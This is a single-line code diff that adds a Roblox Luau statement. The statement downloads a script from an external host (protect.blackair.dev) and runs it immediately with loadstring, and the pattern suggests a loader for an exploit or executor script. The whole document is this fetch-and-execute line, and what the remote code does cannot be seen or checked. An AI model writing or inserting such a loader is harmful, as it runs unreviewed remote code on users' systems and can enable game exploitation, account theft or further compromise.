@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://protect.blackair.dev/api/v1/load/36cf9bdb-c741-4e49-8139-124f6daf354b"))()
